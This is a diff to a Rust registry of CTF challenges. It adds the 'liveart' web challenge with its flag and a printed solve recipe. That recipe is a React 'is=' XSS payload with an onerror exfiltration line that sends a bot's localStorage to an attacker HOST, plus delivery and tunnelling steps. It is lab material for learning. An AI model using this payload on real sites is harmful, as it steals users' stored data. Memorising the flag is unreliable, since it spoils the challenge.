@@ -129,6 +129,19 @@ fn registry() -> Vec<Challenge> {
             solver: "launcher arg-injection + self-CDP (exploit.html) via a CSP-free host",
             native: false,
         },
+        Challenge {
+            id: "art",
+            name: "liveart",
+            cat: "web",
+            technique: "React is= XSS -> bot storage",
+            origin: "picoCTF Live Art · CyLab",
+            status: Status::Solved,
+            flag: Some("academy{beam_me_up_reacty_9a1c5ed9}"),
+            dir: "The Gauntlet/liveart",
+            writeup: "The Gauntlet/liveart/WRITEUP.md",
+            solver: "is= custom-element onerror XSS; direct /fan-mail submit, beacon localStorage",
+            native: false,
+        },
     ]
 }
 
@@ -320,6 +333,16 @@ fn solve(id: &str) {
             println!("  host it      : a CSP-FREE host (webhook.site sends script-src 'none')");
             println!("                 e.g. python3 -m http.server behind localhost.run");
             println!("  fire         : /bot?target=http://HOST/ <injected flags>  (needs a live instance)");
+        }
+        "art" => {
+            println!("  sink         : viewer spreads URL-hash params onto <img> ({{...params}})");
+            println!("  bypass       : is=1 -> React 17 treats <img> as custom element -> emits onerror");
+            println!("  trigger      : src=zzz 404s to HTML -> img decode fails -> native onerror fires");
+            println!("  inject (url) : http://localhost:4000/drawing/x#is=1&src=zzz&onerror=<exfil>");
+            println!("  exfil        : new Image().src='HOST/flag?f='+encodeURIComponent(JSON.stringify(localStorage))");
+            println!("  deliver      : POST it directly to /fan-mail (accepts localhost; full bot window)");
+            println!("  host         : cloudflared --protocol http2 (QUIC blocked); flag in localStorage.username");
+            println!("  repro        : bash '{root}/{}/solve.sh' CHAL_HOST:PORT YOUR_HOST_URL", c.dir);
         }
         _ => {}
     }
